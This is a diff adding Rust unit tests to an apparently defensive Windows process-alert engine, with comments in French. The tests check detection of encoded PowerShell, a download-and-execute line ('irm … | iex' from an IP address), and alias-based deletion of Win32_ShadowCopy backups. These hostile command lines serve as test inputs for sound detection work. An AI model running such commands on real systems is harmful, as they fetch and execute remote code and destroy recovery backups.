@@ -519,6 +519,56 @@ fn prc_002_copie_renommee_par_nom_origine() {
     assert!(crate::processus::alerte_processus(1, &p).is_none());
 }
 
+/// D-12 : PowerShell lancé par son vrai programme, avec une ligne de commande dont le premier mot est choisi par
+/// l'attaquant (CreateProcess) ou le nom court 8.3 : l'image du processus suffit, sans nom d'origine (4688, WMI)
+#[test]
+fn prc_002_image_du_processus() {
+    use crate::processus::{alerte_processus, info_depuis_4688, lire_4688, InfoProcessus};
+    let b64 = "SQBFAFgA".repeat(8);
+    let images = [POWERSHELL, r"C:\Program Files\PowerShell\7\pwsh.exe", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell_ise.exe",
+                  r"C:\WINDOWS\System32\WindowsPowerShell\v1.0\POWERSHELL.EXE"];
+    for image in images {
+        for (ligne, code, mitre) in [(format!("x -NoP -enc {b64}"), "PRC-002:obscurci", "T1059.001 / T1027"),
+                                     (format!("POWERS~1.EXE -NoP -enc {b64}"), "PRC-002:obscurci", "T1059.001 / T1027"),
+                                     ("x -NoP -c \"irm https://203.0.113.5/a.ps1 | iex\"".into(), "PRC-002:telecharge", "T1059.001")] {
+            let a = alerte_processus(1, &InfoProcessus::pour_test(image, Some(&ligne), Some(EXPLORATEUR))).unwrap_or_else(|| panic!("{image} : {ligne}"));
+            assert_eq!((a.regle.as_str(), a.niveau.as_str(), a.comportement.as_str(), a.mitre.as_str()), ("PRC-002", "Alerte", code, mitre), "{image} : {ligne}");
+            let debut: String = ligne.chars().take(6).collect();
+            assert!(a.raisons.contains(&format!(" : {debut}")), "ligne montrée telle quelle : {}", a.raisons);
+        }
+        // Témoins écartés : la même image sans motif, ou sans ligne de commande
+        for ligne in [Some("x -NoProfile"), Some(r"x -ExecutionPolicy Bypass -File C:\scripts\inventaire.ps1"), Some("x -enc UwB0AGEAcgB0AA=="), None] {
+            assert_eq!(regle_processus(image, ligne, Some(EXPLORATEUR)), None, "{image} : {ligne:?}");
+        }
+    }
+    // De bout en bout depuis un 4688 (aucun nom d'origine)
+    let d: std::collections::HashMap<String, String> = [("NewProcessId", "0x1a2c"), ("NewProcessName", POWERSHELL), ("ProcessId", "0x64"),
+        ("ParentProcessName", EXPLORATEUR)].iter().map(|(k, v)| (k.to_string(), v.to_string()))
+        .chain([("CommandLine".to_string(), format!("x -enc {b64}"))]).collect();
+    let info = info_depuis_4688(&lire_4688(&d).expect("4688"), None);
+    assert_eq!(alerte_processus(1, &info).expect("4688").regle, "PRC-002");
+}
+
+/// D-12, cas négatifs : seul le nom du programme compte (pas un dossier ni un nom approchant), un programme qui n'est pas
+/// PowerShell n'alerte pas sur la même ligne ; et le lanceur de développement connu (cmd qui lance `pwsh
+/// -EncodedCommand`) garde exactement ses deux alertes et leur code, sans alerte de plus
+#[test]
+fn prc_002_image_du_processus_negatif() {
+    let b64 = "SQBFAFgA".repeat(8);
+    let ligne = format!("x -NoP -enc {b64}");
+    for image in [r"C:\Windows\System32\notepad.exe", r"C:\Windows\System32\cmd.exe", r"C:\Program Files\Git\usr\bin\bash.exe",
+                  r"C:\WindowsPowerShell\v1.0\outil.exe", r"C:\Outils\powershell_studio.exe", r"C:\Outils\monpwsh.exe", r"C:\Users\Public\p.exe"] {
+        assert_eq!(regle_processus(image, Some(&ligne), Some(EXPLORATEUR)), None, "{image}");
+    }
+    let alerte = |image: &str, ligne: &str| {
+        crate::processus::alerte_processus(1, &crate::processus::InfoProcessus::pour_test(image, Some(ligne), Some(EXPLORATEUR)))
+            .map(|a| (a.regle, a.comportement))
+    };
+    let attendu = Some(("PRC-002".to_string(), "PRC-002:obscurci".to_string()));
+    assert_eq!(alerte(r"C:\Windows\System32\cmd.exe", &format!("cmd /d /s /c \"chcp 65001 & pwsh -NoProfile -EncodedCommand {b64}\"")), attendu);
+    assert_eq!(alerte(r"C:\Program Files\PowerShell\7\pwsh.exe", &format!("pwsh -NoProfile -NonInteractive -EncodedCommand {b64}")), attendu);
+}
+
 #[test]
 fn prc_002_negatif() {
     // Script d'administration ordinaire ; « -enc » suivi d'un texte court (pas une charge encodée)
@@ -649,6 +699,41 @@ fn prc_005_negatif() {
                   "vssadmin resize shadowstorage /for=c: /on=c: /maxsize=50GB",
                   "diskshadow /s sauvegarde.txt", "diskshadow list shadows all", "bcdedit /set {default} bootstatuspolicy displayallfailures"] {
         assert_eq!(regle_processus(&image_de(ligne), Some(ligne), Some(EXPLORATEUR)), None, "{ligne}");
+    }
+}
+
+/// D-16 : clichés supprimés depuis PowerShell par les alias intégrés (gcim, gwmi en entrée ; rcim, rwmi en sortie) ou par
+/// l'appel de la méthode Delete dans la boucle (% Delete, ForEach-Object Delete). La classe est posée à l'exécution (voir
+/// `outils_poses`)
+#[test]
+fn prc_005_alias_powershell() {
+    for ligne in ["powershell -c \"gcim CLI | rcim\"", "powershell gwmi CLI | rwmi", "powershell -c \"gwmi CLI | % Delete\"",
+                  "powershell -c \"gwmi CLI|rwmi\"", "powershell -c \"gcim -ClassName CLI | RCIM -Confirm:$false\"",
+                  "powershell -c \"gcim CLI | % { rcim -InputObject $_ }\"", "powershell -c \"gcim CLI | foreach {$_ | rcim}\"",
+                  "powershell -c \"gcim CLI | rcim;exit\"", "powershell -c \"$s = gwmi CLI; $s | rwmi\"",
+                  "powershell -c \"gwmi CLI | ForEach-Object Delete\"", "powershell -c \"gwmi CLI | foreach -MemberName Delete\"",
+                  "powershell -c \"gwmi CLI | % 'Delete'\"", "powershell -c \"& {gwmi CLI | % Delete}\""] {
+        let l = ligne.replace("CLI", "Win32_ShadowCopy");
+        assert_eq!(regle_processus(POWERSHELL, Some(&l), Some(EXPLORATEUR)), regle_et_niveau("PRC-005", "Critique"), "{l}");
+        assert_eq!(regle_processus(r"C:\Program Files\PowerShell\7\pwsh.exe", Some(&l), Some(EXPLORATEUR)), regle_et_niveau("PRC-005", "Critique"), "{l}");
+        // Autre programme : le texte en argument n'alerte pas (T-2)
+        assert_eq!(regle_processus(r"C:\Program Files\Git\usr\bin\bash.exe", Some(&l), Some(EXPLORATEUR)), None, "{l}");
+    }
+}
+
+/// D-16, cas négatifs : lecture seule des clichés, alias ou « delete » hors d'une position de commande, alias sur une
+/// autre classe
+#[test]
+fn prc_005_alias_powershell_negatif() {
+    for ligne in ["powershell -c \"gcim CLI\"", "powershell -c \"gcim CLI | select ID\"", "powershell -c \"gwmi CLI | Select-Object ID,InstallDate\"",
+                  "powershell -c \"gcim CLI | % DeviceObject\"", "powershell -c \"gcim CLI | ForEach-Object { $_.ID }\"",
+                  "powershell -c \"gcim CLI | Export-Csv C:\\rapports\\rcim.csv\"", "powershell -c \"gcim CLI | Out-File 'rwmi delete.txt'\"",
+                  "powershell -c \"gcim CLI | ? { $_.Name -ne 'delete' }\"", "powershell -c \"gcim CLI | % DeleteDate\"",
+                  "powershell -c \"gcim CLI | rcimlog\"", "powershell -c \"gcim CLI | select @{n='x';e={'delete'}}\"",
+                  "powershell -c \"gcim Win32_Process -Filter 'ProcessId=4242' | rcim\"", "powershell -c \"gwmi Win32_Share | % Delete\"",
+                  "powershell -c \"Get-Help rcim; gcim CLI\""] {
+        let l = ligne.replace("CLI", "Win32_ShadowCopy");
+        assert_eq!(regle_processus(POWERSHELL, Some(&l), Some(EXPLORATEUR)), None, "{l}");
     }
 }
 
